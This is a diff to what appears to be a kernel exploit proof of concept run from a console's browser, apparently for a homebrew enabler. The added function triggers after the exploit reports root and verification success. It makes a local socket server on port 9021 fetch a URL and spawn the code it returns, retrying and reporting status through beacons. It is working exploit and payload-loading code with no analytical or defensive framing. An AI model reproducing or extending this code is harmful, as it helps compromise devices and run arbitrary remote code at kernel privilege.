@@ -182,6 +182,51 @@ function p1410Str(s) {
   return p;
 }
 function p1410Sync(tag, data) { try { send_beacon_sync(tag, data); } catch (e) {} }
+
+// Optional Tester-mode handoff (same as probe757): the Tester server injects
+// HEN_AUTOLOAD_URL into index.html. After a successful probe, ask local
+// socksrv (TCP 9021) to fetch that URL over HTTP and spawn it; no inbound
+// connection to the console is needed.
+let p1410HenAutoloadStarted = false;
+function p1410HenAutoload() {
+  const url = globalThis.HEN_AUTOLOAD_URL;
+  if (!url || p1410HenAutoloadStarted) return;
+  p1410HenAutoloadStarted = true;
+  const target = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(url) + '&t=' + Date.now();
+  let tries = 0;
+  function report(data) {
+    try { if (typeof send_beacon_sync === 'function') send_beacon_sync('HEN_PULL', data); } catch (e) {}
+  }
+  function attempt() {
+    tries++;
+    let settled = false;
+    try {
+      const xhr = new XMLHttpRequest();
+      xhr.open('GET', target, true);
+      xhr.timeout = 20000;
+      xhr.onload = function () {
+        if (settled) return; settled = true;
+        const txt = String(xhr.responseText || '');
+        report(`tries=${tries}|status=${xhr.status}|len=${txt.length}|done=${txt.indexOf('boot step: done') >= 0 ? 1 : 0}|welcome=${txt.indexOf('welcome to AniketosHEN') >= 0 ? 1 : 0}`);
+      };
+      xhr.onerror = function () {
+        if (settled) return; settled = true;
+        if (tries < 20) setTimeout(attempt, 600);
+        else report(`tries=${tries}|status=error`);
+      };
+      xhr.ontimeout = function () {
+        if (settled) return; settled = true;
+        const txt = String(xhr.responseText || '');
+        report(`tries=${tries}|status=timeout|len=${txt.length}|done=${txt.indexOf('boot step: done') >= 0 ? 1 : 0}`);
+      };
+      xhr.send();
+    } catch (e) {
+      if (tries < 20) setTimeout(attempt, 600);
+      else report(`tries=${tries}|status=exception`);
+    }
+  }
+  setTimeout(attempt, 1200);
+}
 function p1410U32(bytes, off) {
   return (bytes[off] | (bytes[off + 1] << 8) | (bytes[off + 2] << 16) | (bytes[off + 3] << 24)) >>> 0;
 }
@@ -2296,6 +2341,9 @@ function poc_done() {
       const err = p1410ReadErrno(v, q);
       if (R === P1410_ROUNDS - 1) {
         p1410Sync('P1410$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|jxEax=0x${(q.jxEax >>> 0).toString(16)}|elfOk=${q.elfOk ? 1 : 0}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|phase=${q.phase}|err=${err}`);
+        if (q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk) {
+          try { p1410HenAutoload(); } catch (e) {}
+        }
         return true;
       }
       return false;
